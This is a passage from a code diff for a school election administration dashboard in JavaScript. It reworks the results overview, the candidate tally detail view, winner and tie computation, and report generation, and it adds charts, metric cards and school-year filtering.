-            + `<div class="alert alert-warning">Charts could not load — the Chart.js library didn't come through from the CDN. Everything else on this page still works; use <strong>Election Detail</strong> for the raw tallies and <strong>Reports &amp; Export</strong> for documents.</div></div>`;
+        el.innerHTML = resultsTabBar() + `
+            <div class="register-heading compact">
+                <div><h2>Results overview</h2><p>Participation and contest status for the selected school year.</p></div>
+            </div>
+            ${yearTools}
+            <div class="empty-state"><span class="empty-code">00</span><h3>No elections in this school year</h3><p>Choose another school year or add an election targeted at this one.</p></div>`;
         return;
     }
 
@@ -3322,13 +4264,13 @@ async function renderOverviewView(){
     try {
         details = await Promise.all(live.map(e => fetch(`${ELECTIONS_API}?id=${e.id}`).then(r => r.json())));
     } catch (e) {
-        el.innerHTML = resultsTabBar() + '<div class="alert alert-error">Could not load election results.</div>';
+        if (renderToken === resultsRenderToken) el.innerHTML = resultsTabBar() + '<div class="alert alert-error">Could not load election results.</div>';
         return;
     }
+    if (renderToken !== resultsRenderToken) return;
     // Cache for the CSV export button on the Detail tab.
     details.forEach(d => { electionDetailsCache[d.id] = d; });
 
-    const nArchived      = allElections.length - details.length;
     const totalPositions = details.reduce((a,d) => a + (d.positions || []).length, 0);
     const totalBallots   = details.reduce((a,d) => a + (d.ballots_cast || 0), 0);
 
@@ -3349,43 +4291,38 @@ async function renderOverviewView(){
     // honest headline is the largest single-election turnout.
     const anyVoted = details.filter(d => (d.ballots_cast || 0) > 0).length;
     const bestTurnout = details.reduce((best, d) =>
-        (d.turnout_pct || 0) > (best.turnout_pct || 0) ? d : best, details[0]);
+        resultTurnoutPercent(d) > resultTurnoutPercent(best) ? d : best, details[0]);
 
-    const votesCasted   = totalBallots > 0;
-    const turnoutTone   = !votesCasted ? 'tone-neutral'
-                        : (bestTurnout && bestTurnout.turnout_pct < 30 ? 'tone-warn' : 'tone-good');
+    const openNow = details.filter(d => d.status === 'ongoing').length;
+    const closedCount = details.filter(d => electionStatusGroup(d.status) === 'closed').length;
+    const totalDecided = details.reduce((sum, detail) => sum + (detail.positions || []).filter(position => (position.candidates || []).some(candidate => (candidate.vote_count || 0) > 0)).length, 0);
+    const bestTurnoutPct = resultTurnoutPercent(bestTurnout);
 
     const strip = `
-    <div class="stat-strip">
-        <div class="stat-tile tone-neutral">
-            <div class="k">Elections open now</div>
-            <div class="v">${details.length}</div>
-            <div class="s">${details.length === 1 ? 'One election' : `${details.length} elections`} accepting votes</div>
-            <div class="hint">${nArchived ? `${nArchived} archived ${nArchived===1?'election':'elections'} hidden from this view` : 'Nothing archived yet'}</div>
-        </div>
-        <div class="stat-tile tone-neutral">
-            <div class="k">Positions on the ballot</div>
-            <div class="v">${totalPositions}</div>
-            <div class="s">Across ${details.length === 1 ? 'this election' : 'these elections'}</div>
-            <div class="hint">Each position has its own winner; see <strong>Election Detail</strong> for candidates</div>
-        </div>
-        <div class="stat-tile tone-neutral">
-            <div class="k">Ballots recorded</div>
-            <div class="v">${totalBallots}</div>
-            <div class="s">${anyVoted ? `In ${anyVoted} of ${details.length} elections` : 'No ballots yet'}</div>
-            <div class="hint">One ballot per person per election, not one per vote cast</div>
-        </div>
-        <div class="stat-tile ${turnoutTone}">
-            <div class="k">Best turnout so far</div>
-            <div class="v">${bestTurnout ? (bestTurnout.turnout_pct || 0) : 0}%</div>
-            <div class="s">${bestTurnout ? escapeHtml(shortName(bestTurnout.name, 28)) : '—'}</div>
-            <div class="hint">Highest of any open election. Turnout differs per faculty, so it is not added up</div>
-        </div>
+    <section class="ops-ledger results-ledger" aria-label="Results summary">
+        ${metricCard({label:'Contests tracked', value:details.length, detail:`${openNow} currently accepting ballots · ${closedCount} ended`, percent:details.length ? Math.round((openNow / details.length) * 100) : null, ratioLabel:'Accepting ballots'})}
+        ${metricCard({label:'Ballot positions', value:totalPositions, detail:`${totalDecided} of ${totalPositions} positions have votes`, percent:totalPositions ? Math.round((totalDecided / totalPositions) * 1000) / 10 : null, ratioLabel:'With votes'})}
+        ${metricCard({label:'Ballots recorded', value:totalBallots, detail:anyVoted ? `Participation in ${anyVoted} of ${details.length} contests` : 'No ballots submitted yet', percent:details.length ? Math.round((anyVoted / details.length) * 100) : null, ratioLabel:'Contests with ballots'})}
+        ${metricCard({label:'Highest turnout', value:`${bestTurnoutPct}%`, detail:bestTurnout ? shortName(bestTurnout.name, 32) : 'No participation yet', percent:bestTurnoutPct, ratioLabel:'Highest turnout'})}
+    </section>`;
+
+    const charts = `
+    <div class="chart-grid results-chart-grid" aria-label="Results comparisons">
+        <section class="chart-card">
+            <div class="chart-card-head"><h3 class="chart-card-title">Recent election turnout</h3><span>Up to 8 contests</span></div>
+            <p class="chart-card-sub">Share of eligible students who submitted a ballot in each election's own scope.</p>
+            <div class="chart-box tall"><canvas id="resultsTurnoutChart" role="img" aria-label="Turnout for the eight most recent started elections. Exact figures are in the participation register below."></canvas></div>
+        </section>
+        <section class="chart-card">
+            <div class="chart-card-head"><h3 class="chart-card-title">Ballots by organization</h3><span>Started elections</span></div>
+            <p class="chart-card-sub">These are ballot records, not unique students; one student may vote in SSG and faculty contests.</p>
+            <div class="chart-box tall"><canvas id="resultsBallotsChart" role="img" aria-label="Ballots recorded for each school-wide or faculty organization. Exact figures are in the participation register below."></canvas></div>
+        </section>
     </div>`;
 
     // ---- Per-election summary table: the actual "outside" view ----------
     const rows = details.map(d => {
-        const pct = d.turnout_pct || 0;
+        const pct = resultTurnoutPercent(d);
         const positions = d.positions || [];
         const decided = positions.filter(p => (p.candidates || []).some(c => (c.vote_count || 0) > 0)).length;
         const ties = positions.filter(p => computeWinners(p).tie).length;
@@ -3393,10 +4330,11 @@ async function renderOverviewView(){
         return `
         <tr>
             <td>
+                <span class="record-code">E-${String(d.id).padStart(3, '0')}</span>
                 <span class="ov-name">${escapeHtml(d.name)}</span>
                 <span class="ov-sub">${d.type === 'DSG' ? escapeHtml(d.department || 'No faculty set') : 'School-wide (SSG)'}${d.target_school_year_label ? ' · SY ' + escapeHtml(d.target_school_year_label) : ''}</span>
             </td>
-            <td><span class="status-large ${statusClass(d.status)}" style="transform:scale(.85);display:inline-flex;"><span class="status-dot"></span>${statusLabel(d.status)}</span></td>
+            <td><span class="status-large ${statusClass(d.status)}"><span class="status-dot"></span>${statusLabel(d.status)}</span></td>
             <td class="num">${d.ballots_cast || 0} / ${d.eligible_voters || 0}</td>
             <td>
                 <div class="meter">
@@ -3405,23 +4343,21 @@ async function renderOverviewView(){
                 </div>
             </td>
             <td class="num">${decided} / ${positions.length}${ties ? ` <span class="status-pill suspended">${ties} tied</span>` : ''}</td>
-            <td class="num"><button class="btn btn-secondary btn-sm" onclick="resultsView='detail'; renderResults(${d.id});">View</button></td>
+            <td class="num"><button class="btn btn-secondary btn-sm" onclick="resultsView='detail'; renderResults(${d.id});">Open</button></td>
         </tr>`;
     }).join('');
 
     const table = `
-    <div class="chart-card span-full">
-        <div class="chart-card-head"><h3 class="chart-card-title">Each open election at a glance</h3></div>
-        <p class="chart-card-sub">One row per election. "Ballots" counts people who voted against the students eligible in that election's own scope.</p>
-        <div style="overflow-x:auto;">
+    <section class="ops-panel results-panel">
+        <div class="ops-panel-heading"><div><span class="eyebrow">Participation register</span><h3>Contest-by-contest turnout</h3></div><span>${details.length} records</span></div>
+        <p class="ops-panel-intro">Ballots count people who voted against students eligible within each election's own scope.</p>
+        <div class="table-scroll">
         <table class="ov-table">
-            <thead><tr>
-                <th>Election</th><th>Status</th><th class="num">Ballots</th><th>Turnout</th><th class="num">Positions decided</th><th></th>
-            </tr></thead>
+            <thead><tr><th scope="col">Election</th><th scope="col">Status</th><th scope="col" class="num">Ballots</th><th scope="col">Turnout</th><th scope="col" class="num">Positions decided</th><th scope="col"><span class="sr-only">Actions</span></th></tr></thead>
             <tbody>${rows}</tbody>
         </table>
         </div>
-    </div>`;
+    </section>`;
 
     // ---- What needs a human decision ------------------------------------
     const flags = [];
@@ -3430,7 +4366,7 @@ async function renderOverviewView(){
             const w = computeWinners(p);
             if (w.tie) {
                 flags.push({
-                    tone: 'warn', icon: '⚠',
+                    tone: 'warn',
                     text: `<strong>${escapeHtml(d.name)}</strong> — "${escapeHtml(p.title)}" is tied at ${w.cutoffVotes} vote${w.cutoffVotes===1?'':'s'}. There is no winner until you break the tie.`,
                 });
             }
@@ -3438,33 +4374,35 @@ async function renderOverviewView(){
         const anyVotes = (d.positions || []).some(p => (p.candidates || []).some(c => (c.vote_count || 0) > 0));
         if (!anyVotes) {
             flags.push({
-                tone: 'info', icon: '○',
+                tone: 'info',
                 text: `<strong>${escapeHtml(d.name)}</strong> has no ballots yet${d.status === 'scheduled' ? ' — it has not opened for voting' : ''}.`,
             });
         }
     });
 
     const flagsHtml = flags.length ? `
-    <div class="chart-card span-full">
-        <div class="chart-card-head"><h3 class="chart-card-title">Needs your attention</h3></div>
-        <p class="chart-card-sub">Things the numbers above cannot resolve on their own.</p>
+    <section class="ops-panel attention-panel">
+        <div class="ops-panel-heading"><div><span class="eyebrow">Human review</span><h3>Needs your attention</h3></div><span>${flags.length} flags</span></div>
+        <p class="ops-panel-intro">Issues the numbers cannot resolve on their own.</p>
         <div class="ov-flags">
-            ${flags.slice(0, 8).map(f => `<div class="ov-flag ${f.tone}"><span class="flag-icon">${f.icon}</span><span>${f.text}</span></div>`).join('')}
+            ${flags.slice(0, 8).map(f => `<div class="ov-flag ${f.tone}"><span class="flag-code">${f.tone === 'warn' ? 'Review' : 'Notice'}</span><span>${f.text}</span></div>`).join('')}
         </div>
-        ${flags.length > 8 ? `<p class="chart-legend-note">+ ${flags.length - 8} more</p>` : ''}
-    </div>` : '';
+        ${flags.length > 8 ? `<p class="chart-legend-note">+ ${flags.length - 8} more flags</p>` : ''}
+    </section>` : '';
 
     el.innerHTML = resultsTabBar() + `
-    <div class="card" style="margin-bottom:1.25rem;">
-        <h2 class="section-title" style="margin-top:0;">Overview</h2>
-        <p class="muted" style="margin-top:-.5rem;">The state of every open election at a glance. Candidate-level tallies and controls live in <strong>Election Detail</strong>.</p>
+    <div class="register-heading compact">
+        <div><h2>Results overview</h2><p>Participation and contest status for the selected school year. Candidate-level tallies and publication controls are in election detail.</p></div>
     </div>
+    ${yearTools}
     ${strip}
-    <div class="chart-grid">
+    ${charts}
+    <div class="results-workspace">
         ${table}
         ${flagsHtml}
     </div>`;
 
+    renderResultsCharts(details);
 }
 
 // Truncates a long election name for a tile, without cutting mid-word when
@@ -3477,10 +4415,40 @@ function shortName(name, max){
     return (sp > max * 0.6 ? cut.slice(0, sp) : cut) + '…';
 }
 
+function adminResultRowsHtml(position, status){
+    const candidates = position.candidates || [];
+    if (!candidates.length) return '<p class="muted">No candidates on this position.</p>';
+    const total = candidates.reduce((sum, candidate) => sum + (candidate.vote_count || 0), 0);
+    const outcome = computeWinners(position);
+    const winners = new Set(outcome.winners);
+    const tiedCandidates = new Set(outcome.tiedCandidates);
+    const resultsFinal = ['closed', 'archived', 'ended'].includes(status);
+    return candidates.map(candidate => {
+        const votes = candidate.vote_count || 0;
+        const pct = total > 0 ? Math.round((votes / total) * 100) : 0;
+        const isWinner = total > 0 && winners.has(candidate);
+        const isCutoffTie = total > 0 && tiedCandidates.has(candidate);
+        const stateClass = isWinner ? ' is-winner' : (isCutoffTie ? ' is-cutoff-tie' : '');
+        const badge = isWinner
+            ? `<span class="leader-badge">${resultsFinal ? 'Winner' : 'Leading'}</span>`
+            : (isCutoffTie ? '<span class="leader-badge">Cutoff tie</span>' : '');
+        const candidateMeta = [candidate.department, candidate.candidate_year].filter(Boolean).join(' · ');
+        return `
+        <div class="result-row${stateClass}">
+            <div class="result-header">
+                <span>${badge}${escapeHtml(candidate.name)} ${candidate.party && candidate.party !== 'No Party / Independent' ? `<span class="candidate-party">${escapeHtml(candidate.party)}</span>` : ''}</span>
+                <strong>${votes} <small>vote${votes === 1 ? '' : 's'} · ${pct}%</small></strong>
+            </div>
+            ${candidateMeta ? `<div class="candidate-meta">${escapeHtml(candidateMeta)}</div>` : ''}
+            <div class="progress-bar-track"><div class="progress-bar-fill" style="width:${pct}%;"></div></div>
+        </div>`;
+    }).join('');
+}
+
 // ------------------------------------------------------------------
 // ELECTION DETAIL — the tallies, plus the controls that change something
 // ------------------------------------------------------------------
-async function renderDetailView(focusId){
+async function renderDetailView(focusId, renderToken = resultsRenderToken){
     const el = document.getElementById('panel-results');
 
     el.innerHTML = `
@@ -3490,30 +4458,42 @@ async function renderDetailView(focusId){
     try {
         const res = await fetch(ELECTIONS_API);
         const allElections = await res.json();
-        // Archived elections don't clutter the general Results view — view
-        // their results from the Archive tab instead (same underlying data,
-        // just scoped to one election via focusId below).
-        const elections = focusId
-            ? allElections.filter(e => String(e.id) === String(focusId))
-            : allElections.filter(e => e.status !== 'archived');
+        if (renderToken !== resultsRenderToken) return;
 
-        let html = (!focusId ? resultsTabBar() : '') + '<p class="muted" style="margin-top:0;">Admins can always see live results here, regardless of the student-facing visibility setting.</p>';
         if (focusId) {
-            html = `<button class="btn btn-secondary btn-sm" onclick="resultsView='detail'; renderResults()">&larr; Back to all results</button>` + html;
+            const focusedElection = allElections.find(e => String(e.id) === String(focusId));
+            if (focusedElection && focusedElection.target_school_year_id != null) {
+                resultsSchoolYearId = String(focusedElection.target_school_year_id);
+            }
         }
+        ensureResultsSchoolYearId();
+        const scopedElections = filterResultsElections(allElections, resultsSchoolYearId);
+        const elections = focusId
+            ? scopedElections.filter(e => String(e.id) === String(focusId))
+            : scopedElections.filter(e => e.status !== 'draft');
+
+        let html = (!focusId ? resultsTabBar() : '');
+        if (focusId) {
+            html += `<div class="results-back-row"><button class="btn btn-secondary btn-sm" onclick="resultsView='detail'; renderResults()">&larr; Results desk</button></div>`;
+        }
+        html += resultsSchoolYearPicker(allElections);
+        html += `
+            <div class="register-heading compact">
+                <div><span class="eyebrow">${focusId ? 'Selected contest' : 'Candidate tallies'}</span><h2>${focusId ? 'Official result record' : 'Election detail'}</h2><p>Administrators can always inspect live results. Student publication is controlled separately for each election.</p></div>
+            </div>`;
 
         if (!elections.length) {
-            html += `<div class="coming-soon">${focusId ? 'That election could not be found.' : 'No elections yet.'}</div>`;
+            html += `<div class="empty-state"><span class="empty-code">00</span><h3>${focusId ? 'Election not found in this school year' : 'No election records in this school year'}</h3><p>${focusId ? 'Return to the register and choose another record.' : 'Choose another school year or create an election targeted at this one.'}</p></div>`;
         } else {
             const details = await Promise.all(elections.map(e => fetch(`${ELECTIONS_API}?id=${e.id}`).then(r => r.json())));
+            if (renderToken !== resultsRenderToken) return;
 
             details.forEach(detail => {
                 // Populate the cache in the same pass that builds the markup,
                 // so the CSV button below can never render before its data
                 // exists. (It previously depended on this loop having run.)
                 electionDetailsCache[detail.id] = detail;
-                const visibleToStudents = detail.results_visibility === 'always'
-                    || (detail.results_visibility === 'after' && (detail.status === 'closed' || detail.status === 'archived'));
+                const visibleToStudents = detail.public_results_visible === true;
 
                 // Per-election figures. Each one states what it counts, and the
                 // turnout tile says WHICH population the denominator is — a
@@ -3525,51 +4505,35 @@ async function renderDetailView(focusId){
                 const posList = detail.positions || [];
                 const decidedCount = posList.filter(p => (p.candidates||[]).some(c => (c.vote_count||0) > 0)).length;
                 const tieCount = posList.filter(p => computeWinners(p).tie).length;
-                const turnoutPct = detail.turnout_pct || 0;
-                const meterCls = turnoutPct === 0 ? 'none' : turnoutPct < 30 ? 'low' : '';
-                const turnoutTone = turnoutPct === 0 ? 'tone-neutral' : turnoutPct < 30 ? 'tone-warn' : 'tone-good';
+                const turnoutPct = resultTurnoutPercent(detail);
+                const averageVotes = posList.length ? (detail.vote_count || 0) / posList.length : 0;
+                const voteDensity = Number.isInteger(averageVotes) ? String(averageVotes) : averageVotes.toFixed(1);
 
                 const figures = `
-                <div class="stat-strip" style="margin-top:1rem;margin-bottom:0;">
-                    <div class="stat-tile ${turnoutTone}">
-                        <div class="k">Turnout</div>
-                        <div class="v">${turnoutPct}%</div>
-                        <div class="s">${detail.ballots_cast || 0} of ${detail.eligible_voters || 0} people voted</div>
-                        <div class="hint">Eligible means ${escapeHtml(scope)}</div>
-                    </div>
-                    <div class="stat-tile tone-neutral">
-                        <div class="k">Positions</div>
-                        <div class="v">${posList.length}</div>
-                        <div class="s">${decidedCount} ${decidedCount === 1 ? 'has' : 'have'} votes recorded</div>
-                        <div class="hint">${tieCount ? `${tieCount} tied — needs a manual decision` : 'No ties'}</div>
-                    </div>
-                    <div class="stat-tile tone-neutral">
-                        <div class="k">Votes cast</div>
-                        <div class="v">${detail.vote_count || 0}</div>
-                        <div class="s">Across all ${posList.length} positions</div>
-                        <div class="hint">One vote per person per position, so this is larger than the ballot count</div>
-                    </div>
-                </div>`;
+                <section class="ops-ledger detail-ledger" aria-label="Election figures">
+                    ${metricCard({label:'Turnout', value:`${turnoutPct}%`, detail:`${detail.ballots_cast || 0} ballots cast · ${detail.eligible_voters || 0} eligible · ${scope}`, percent:turnoutPct, ratioLabel:'Ballots cast'})}
+                    ${metricCard({label:'Positions', value:posList.length, detail:`${decidedCount} with votes${tieCount ? ` · ${tieCount} tied` : ' · no ties'}`, percent:posList.length ? Math.round((decidedCount / posList.length) * 1000) / 10 : null, ratioLabel:'With votes'})}
+                    ${metricCard({label:'Candidate votes', value:detail.vote_count || 0, detail:`Across all ballot positions · ${voteDensity} votes per position`})}
+                </section>`;
 
                 html += `
-                <div class="card results-block">
-                    <div class="rm-head">
+                <article class="ops-panel election-result-record">
+                    <header class="result-record-heading">
                         <div>
-                            <h3 style="margin:0;">${escapeHtml(detail.name)}</h3>
-                            <span class="status-large ${statusClass(detail.status)}" style="margin-top:.4rem;"><span class="status-dot"></span>${statusLabel(detail.status)}</span>
-                            ${syBadgeHtml(detail.target_school_year_label)}
+                            <span class="record-code">E-${String(detail.id).padStart(3, '0')}</span>
+                            <h3>${escapeHtml(detail.name)}</h3>
+                            <div class="record-badges"><span class="status-large ${statusClass(detail.status)}"><span class="status-dot"></span>${statusLabel(detail.status)}</span>${syBadgeHtml(detail.target_school_year_label)}</div>
                         </div>
-                        <button class="btn btn-secondary btn-sm" onclick="exportResultsCSV(electionDetailsCache[${detail.id}])">⬇ Export CSV</button>
-                    </div>
+                        <button class="btn btn-secondary btn-sm" onclick="exportResultsCSV(electionDetailsCache[${detail.id}])">Export CSV</button>
+                    </header>
                     ${figures}
-                    <div class="results-visibility-row" style="margin-top:1rem;">
-                        <span class="vis-label">Student visibility:</span>
+                    <div class="publication-row">
+                        <div><strong>Student publication</strong><span>${visibleToStudents ? 'Results are currently visible to students.' : 'Results are currently hidden from students.'} Public results are limited to the current school year and one calendar month after the election ends.</span></div>
                         ${visibilityButtons(detail.id, detail.results_visibility)}
-                        <span class="muted" style="font-size:.78rem;">${visibleToStudents ? '(currently visible to students)' : '(currently hidden from students)'}</span>
                     </div>
-                    <hr style="border:none;border-top:1px solid var(--line);margin:1rem 0;">`;
+                    <div class="result-divider"></div>`;
 
-                const positions = detail.positions || [];
+                const positions = detail.outcome?.positions || detail.positions || [];
                 if (!positions.length) {
                     html += '<p class="muted">No positions set up yet.</p>';
                 }
@@ -3582,22 +4546,16 @@ async function renderDetailView(focusId){
                 positions.forEach((pos, posIdx) => {
                     const cands = pos.candidates || [];
                     const total = cands.reduce((a,c) => a + (c.vote_count || 0), 0);
-                    const yearNote = pos.year_restriction ? ` <span class="muted" style="font-size:.75rem;font-weight:400;">— visible only to ${escapeHtml(pos.year_restriction)}</span>` : '';
+                    const yearNote = pos.year_restriction ? `<span class="year-note">Visible only to ${escapeHtml(pos.year_restriction)}</span>` : '';
                     const tie = computeWinners(pos).tie;
                     const uncontested = cands.length === 1;
-                    const topVotes = cands.length ? Math.max(...cands.map(c => c.vote_count || 0)) : 0;
-                    const leaders = cands.filter(c => (c.vote_count || 0) === topVotes && topVotes > 0);
                     const seats = pos.winner_count || 1;
 
-                    html += `<div style="margin-bottom:1.5rem;">
-                        <div class="report-row" style="padding-top:0;border-bottom:none;">
-                            <h4 style="margin:0;font-size:.95rem;">${escapeHtml(pos.title)}${yearNote}</h4>
-                            <span class="muted" style="font-size:.76rem;">
-                                ${total} vote${total===1?'':'s'} cast · ${seats > 1 ? `${seats} winner${seats===1?'':'s'}` : '1 winner'}
-                                ${tie ? ' · <span class="status-pill suspended">TIE</span>' : ''}
-                                ${uncontested ? ' · <span class="status-pill normal">UNCONTESTED</span>' : ''}
-                            </span>
-                        </div>`;
+                    html += `<section class="position-result">
+                        <header class="position-result-heading">
+                            <div><h4>${escapeHtml(pos.title)}</h4>${yearNote}</div>
+                            <span>${total} vote${total===1?'':'s'} cast · ${seats > 1 ? `${seats} seats to fill` : '1 seat to fill'}${tie ? ' · <span class="status-pill suspended">Tie</span>' : ''}${uncontested ? ' · <span class="status-pill normal">Uncontested</span>' : ''}</span>
+                        </header>`;
 
                     if (!cands.length) {
                         html += '<p class="muted">No candidates on this position.</p>';
@@ -3608,163 +4566,140 @@ async function renderDetailView(focusId){
                         // same numbers for ~150px of vertical space. Charts
                         // are reserved for the Overview, where they compare
                         // things a list of rows cannot.
-                        cands.forEach(c => {
-                            const votes = c.vote_count || 0;
-                            const pct = total > 0 ? Math.round((votes/total)*100) : 0;
-                            const isLeader = topVotes > 0 && votes === topVotes;
-                            const candMeta = [c.department, c.candidate_year].filter(Boolean).join(' · ');
-                            html += `
-                            <div class="result-row">
-                                <div class="result-header">
-                                    <span>${isLeader ? '<span style="color:var(--lime-dark);font-weight:700;" title="Currently leading">&#9733;</span> ' : ''}${escapeHtml(c.name)} ${c.party && c.party !== 'No Party / Independent' ? `<span class="muted">· ${escapeHtml(c.party)}</span>` : ''}</span>
-                                    <span>${votes} vote${votes===1?'':'s'} (${pct}%)</span>
-                                </div>
-                                ${candMeta ? `<div class="muted" style="font-size:.76rem;margin-top:.1rem;">${escapeHtml(candMeta)}</div>` : ''}
-                                <div class="progress-bar-track"><div class="progress-bar-fill" style="width:${pct}%;"></div></div>
-                            </div>`;
-                        });
+                        html += adminResultRowsHtml(pos, detail.status);
                         if (uncontested) {
                             html += '<p class="chart-legend-note">Uncontested — only one candidate stood.</p>';
                         }
                     }
-                    html += '</div>';
+                    html += '</section>';
                 });
 
-                html += '</div>';
+                html += '</article>';
             });
         }
 
-        el.innerHTML = html;
+        if (renderToken === resultsRenderToken) el.innerHTML = html;
     } catch (e) {
-        el.innerHTML = '<div class="alert alert-error">Could not load results.</div>';
-      }
-  }
+        if (renderToken === resultsRenderToken) el.innerHTML = '<div class="alert alert-error">Could not load results.</div>';
+    }
+}
 
 // ------------------------------------------------------------------
-// REPORTS — winners-only SSG/DSG reports, grouped by an election's
-// target_school_year (who these officers will actually serve — NOT the
-// raw election dates, since an election held during 2026-2027 is
-// normally FOR 2027-2028). Print preview opens a clean new tab; Export
-// buttons produce a real .xlsx (via SheetJS, loaded in <head>) and a
-// Word-openable .doc (an HTML document served with the Word MIME type —
-// no library needed, and Word opens it natively).
+// REPORTS — print-only official documents
 // ------------------------------------------------------------------
-let reportType = 'SSG'; // 'SSG' | 'DSG'
-let reportTargetSchoolYearId = null;
+let reportType = 'General'; // 'General' | 'SSG' | 'DSG'
+let lastReportData = null;
 
-// Sorts candidates by votes desc, takes the top winner_count as winners,
-// and flags a tie when the candidate just outside the cutoff has the
-// same vote count as the last winner — that's a real ambiguity an admin
-// needs to resolve by hand, not something to silently pick a winner for.
+function reportMatchesType(election){
+    return reportType === 'General' || election.type === reportType;
+}
+
+function reportOrdinal(rank){
+    if (rank % 100 >= 11 && rank % 100 <= 13) return `${rank}th`;
+    return `${rank}${({1:'st',2:'nd',3:'rd'})[rank % 10] || 'th'}`;
+}
+
+function reportCandidateClass(candidate){
+    return `rank-${candidate.rank}${candidate.is_winner ? ' is-winner' : ''}`;
+}
+
 function computeWinners(position){
-    const cands = (position.candidates || []).slice().sort((a,b) => (b.vote_count||0) - (a.vote_count||0));
-    const winnerCount = position.winner_count || 1;
-    if (!cands.length) return { winners: [], tie: false, cutoffVotes: 0 };
-    // Zero votes cast (or an election that hasn't ended): naming the
-    // first N candidates as "winners" would print people as elected
-    // who never were. Report "no votes cast" instead.
-    const totalVotes = cands.reduce((a,c) => a + (c.vote_count||0), 0);
-    if (!totalVotes) return { winners: [], tie: false, cutoffVotes: 0, noVotes: true };
-    const cutoffIdx = Math.min(winnerCount, cands.length) - 1;
-    const cutoffVotes = cands[cutoffIdx].vote_count || 0;
-    const winners = cands.slice(0, winnerCount);
-    const nextOutside = cands[winnerCount];
-    const tie = !!nextOutside && (nextOutside.vote_count || 0) === cutoffVotes && cutoffVotes > 0;
-    return { winners, tie, cutoffVotes };
+    const winnerCount = Math.max(1, position.winner_count || 1);
+    const candidates = (position.candidates || []).slice().sort((a,b) => (b.vote_count||0) - (a.vote_count||0));
+    const noVotes = candidates.length > 0 && candidates.every(c => !(c.vote_count||0));
+    const tie = !!position.has_tie;
+    return {
+        winners: tie ? candidates.filter(c => (c.rank || 0) < winnerCount) : candidates.slice(0, winnerCount),
+        tiedCandidates: tie ? candidates.filter(c => (c.rank || 0) === winnerCount) : [],
+        tie,
+        noVotes,
+        cutoffVotes: position.cutoff_votes || 0,
+    };
 }
 
-// Builds the report's section list from a set of full election details
-// (as returned by ELECTIONS_API?id=X). One section per election, so a
-// DSG report naturally reads as "one block per faculty".
 function buildReportSections(details){
-    return details.map(detail => ({
-        heading: detail.type === 'DSG' ? `${detail.department || 'Faculty'} — ${detail.name}` : detail.name,
-        electionName: detail.name,
-        positions: (detail.positions || []).map(p => {
-            const { winners, tie, noVotes } = computeWinners(p);
-            // noVotes distinguishes "candidates got zero votes" from "no
-            // candidates at all" — both yield empty winners, but the report
-            // must not tell the admin a position had no candidates when it
-            // simply had no votes.
-            return { title: p.title, winners, tie, noVotes: !!noVotes };
-        }),
-    }));
+    return details.map(detail => {
+        const faculty = (settingsData.departments || []).find(d => d.code === detail.department);
+        const electionLabel = detail.type === 'DSG'
+            ? `DSG · ${faculty?.name || detail.department || 'Faculty'}`
+            : 'SSG';
+        const positions = (detail.outcome?.positions || detail.positions || []).map(position => {
+            const candidates = (position.candidates || []).map((candidate, index) => ({
+                ...candidate,
+                rank: candidate.rank || index + 1,
+                vote_count: Number(candidate.vote_count || 0),
+            }));
+            const result = computeWinners({...position, candidates});
+            const rankedCandidates = candidates.map(candidate => ({
+                ...candidate,
+                is_winner: result.winners.includes(candidate),
+            }));
+            return {title: position.title, candidates: rankedCandidates, winnerCount: position.winner_count || 1, ...result};
+        });
+        return {
+            heading: `${electionLabel} — ${detail.name}`,
+            electionLabel,
+            electionName: detail.name,
+            type: detail.type,
+            positions,
+        };
+    });
 }
 
-async function renderReportsView(){
+async function renderReportsView(renderToken = resultsRenderToken){
     destroyResultsCharts();
     const el = document.getElementById('panel-results');
     el.innerHTML = resultsTabBar() + '<div class="skeleton skel-card" style="height:220px;"></div>';
-
     await loadSettingsData();
-    if (reportTargetSchoolYearId === null) {
-        // Default to the school year these elections SERVE (the next one) —
-        // "an election held during 2026-2027 is normally FOR 2027-2028".
-        // String() on both sides: the settings API returns start_year as a
-        // string and the client helper returns a number, so a bare ===
-        // never matched and the report silently defaulted to 2023-2024
-        // via the [0] fallback — showing "no elections" until the admin
-        // picked the right year by hand.
-        reportTargetSchoolYearId = (schoolYearOptions.find(sy => String(sy.start_year) === String(nextSchoolYearStartYearClient())) || schoolYearOptions[0] || {}).id || null;
-    }
+    if (renderToken !== resultsRenderToken) return;
+    ensureResultsSchoolYearId();
 
     let allElections = [];
     try {
-        const res = await fetch(ELECTIONS_API);
-        allElections = await res.json();
-    } catch (e) {
-        el.innerHTML = resultsTabBar() + '<div class="alert alert-error">Could not load elections.</div>';
+        const response = await fetch(ELECTIONS_API);
+        allElections = await response.json();
+    } catch (error) {
+        if (renderToken === resultsRenderToken) el.innerHTML = resultsTabBar() + '<div class="alert alert-error">Could not load elections.</div>';
         return;
     }
-
-    const syOptionsSorted = schoolYearOptions.slice().sort((a,b) => b.start_year - a.start_year);
-    const matching = allElections.filter(e => e.type === reportType && String(e.target_school_year_id) === String(reportTargetSchoolYearId));
-
+    if (renderToken !== resultsRenderToken) return;
+    const scopedElections = filterResultsElections(allElections, resultsSchoolYearId);
+    const matching = scopedElections.filter(reportMatchesType);
     const typePills = `
-        <div class="pill-toggle" style="margin-bottom:1rem;">
-            <button class="${reportType==='SSG'?'selected':''}" onclick="reportType='SSG'; renderReportsView();">SSG Report</button>
-            <button class="${reportType==='DSG'?'selected':''}" onclick="reportType='DSG'; renderReportsView();">DSG Report (All Faculties)</button>
+        <div class="pill-toggle" role="group" aria-label="Report scope">
+            <button type="button" class="${reportType==='General'?'selected':''}" aria-pressed="${reportType==='General'}" onclick="reportType='General'; renderReportsView();">General</button>
+            <button type="button" class="${reportType==='SSG'?'selected':''}" aria-pressed="${reportType==='SSG'}" onclick="reportType='SSG'; renderReportsView();">School-wide SSG</button>
+            <button type="button" class="${reportType==='DSG'?'selected':''}" aria-pressed="${reportType==='DSG'}" onclick="reportType='DSG'; renderReportsView();">Faculty DSG</button>
         </div>`;
-
-    const yearPicker = `
-        <div class="form-row" style="max-width:280px;margin-bottom:1.25rem;">
-            <label>For School Year</label>
-            <select onchange="reportTargetSchoolYearId=this.value?parseInt(this.value):null; renderReportsView();">
-                ${syOptionsSorted.map(sy => `<option value="${sy.id}" ${String(reportTargetSchoolYearId)===String(sy.id)?'selected':''}>${escapeHtml(sy.label)}</option>`).join('')}
-            </select>
-        </div>`;
-
     const listHtml = matching.length
